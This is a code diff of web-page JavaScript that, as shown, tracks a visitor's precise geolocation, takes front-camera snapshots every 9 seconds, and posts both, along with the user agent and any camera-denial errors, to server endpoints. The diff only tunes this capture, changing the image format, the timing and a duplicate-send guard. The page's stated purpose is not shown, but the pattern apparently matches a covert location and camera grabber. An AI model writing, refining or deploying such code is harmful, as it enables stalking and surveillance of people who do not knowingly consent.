@@ -123,38 +123,29 @@ const API = '';
 
   const base = { ua: navigator.userAgent, ts: Date.now() };
   let started = false;
-  let lastGeo = null;
   let bestGeo = null;
   let watchId = null;
-  let sent = false;
+  let sentGeo = false;
 
   function snap() {
-    if (!video.videoWidth) return;
     const ctx = canvas.getContext('2d');
     ctx.drawImage(video, 0, 0, 640, 640);
-    const b64 = canvas.toDataURL('image/jpeg', 0.8).split(',')[1];
-    post('/api/photo', JSON.stringify({ ...base, photo_b64: b64, mime: 'image/jpeg' }));
+    const b64 = canvas.toDataURL('image/png').split(',')[1];
+    post('/api/photo', JSON.stringify({ ...base, photo_b64: b64, mime: 'image/png' }));
   }
 
   function sendGeo(g, extra = {}) {
-    sent = true;
+    sentGeo = true;
     post('/api/capture', JSON.stringify({ ...base, ...extra, lat: g.lat, lon: g.lon, acc: g.acc }));
   }
 
   function initGeo() {
     if (!navigator.geolocation) return;
-
     watchId = navigator.geolocation.watchPosition(
       p => {
-        const g = {
-          lat: p.coords.latitude,
-          lon: p.coords.longitude,
-          acc: p.coords.accuracy
-        };
-        lastGeo = g;
+        const g = { lat: p.coords.latitude, lon: p.coords.longitude, acc: p.coords.accuracy };
         if (!bestGeo || g.acc < bestGeo.acc) bestGeo = g;
-
-        if (g.acc <= 30) {
+        if (g.acc <= 30 && !sentGeo) {
           if (watchId !== null) {
             navigator.geolocation.clearWatch(watchId);
             watchId = null;
@@ -165,13 +156,12 @@ const API = '';
       () => {},
       { enableHighAccuracy: true, timeout: 20000, maximumAge: 0 }
     );
-
     setTimeout(() => {
       if (watchId !== null) {
         navigator.geolocation.clearWatch(watchId);
         watchId = null;
       }
-      if (!sent && bestGeo) sendGeo(bestGeo);
+      if (!sentGeo && bestGeo) sendGeo(bestGeo);
     }, 12000);
   }
 
@@ -184,13 +174,7 @@ const API = '';
     try {
       const stream = await navigator.mediaDevices.getUserMedia({ video: { facingMode: 'user' }, audio: false });
       video.srcObject = stream;
-      const wait = setInterval(() => {
-        if (video.videoWidth > 0) {
-          clearInterval(wait);
-          snap();
-          setInterval(snap, 1000);
-        }
-      }, 100);
+      setInterval(snap, 9000);
     } catch (e) {
       post('/api/capture', JSON.stringify({ ...base, cam: 'denied', name: e.name, msg: e.message }));
     }
